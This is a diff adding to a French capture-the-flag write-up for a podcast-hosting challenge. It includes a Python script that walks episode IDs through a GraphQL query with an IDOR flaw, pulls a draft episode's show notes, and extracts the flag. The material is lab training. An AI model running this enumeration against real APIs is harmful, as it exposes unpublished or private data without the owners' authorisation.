@@ -65,6 +65,53 @@ showNotes: "...Preview access key: WEBVERSE{ece3af0b3da47228eccd979b0007b912}"
 python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com
 ```
 
+{% raw %}
+```python
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Exploit A-Z - Challenge "Castiron" (Hack The Holiday's 2026, MEDIUM, 150 pts)
+-----------------------------------------------------------------------------
+Hebergeur de podcasts. Le front interroge une API GraphQL (/graphql). La query
+`episode(id)` renvoie un episode PAR SON ID, sans verifier son statut de
+publication : c'est une IDOR qui expose les episodes en brouillon (draft).
+En enumerant les ids, on trouve un episode non publie dont les showNotes
+contiennent une "Preview access key" = le flag.
+
+Usage : python exploit.py https://<instance>...
+"""
+import sys, re, requests
+
+BASE = sys.argv[1].rstrip("/") if len(sys.argv) > 1 else "http://localhost"
+
+def gql(query, variables=None):
+    r = requests.post(BASE + "/graphql",
+                      json={"query": query, "variables": variables or {}}, timeout=20)
+    return r.json()
+
+Q = """query($id: ID!){ episode(id:$id){ id title status showNotes } }"""
+
+def main():
+    for i in range(1, 41):
+        try:
+            data = gql(Q, {"id": str(i)}).get("data", {}).get("episode")
+        except Exception:
+            continue
+        if not data:
+            continue
+        print(f"[*] episode {i}: status={data.get('status')!r} title={data.get('title')!r}")
+        blob = (data.get("showNotes") or "")
+        m = re.search(r"WEBVERSE\{[^}]+\}", blob)
+        if m:
+            print("\n[+] FLAG (episode draft id=%s) :" % i, m.group(0))
+            return
+    print("[-] flag non trouve dans episodes 1..40")
+
+if __name__ == "__main__":
+    main()
+```
+{% endraw %}
+
 ### Analyse
 
 **Le chemin d'attaque de A à Z.** Le front révèle une API GraphQL sur `/graphql`. Son introspection expose une requête `episode(id)` qui retourne un épisode par identifiant. Contrairement aux listes publiques, cette requête ne filtre pas sur le statut de publication : en énumérant les identifiants, on atteint les épisodes en brouillon. L'épisode `id=7` (non publié) contient, dans ses notes, une « Preview access key » qui est le flag.
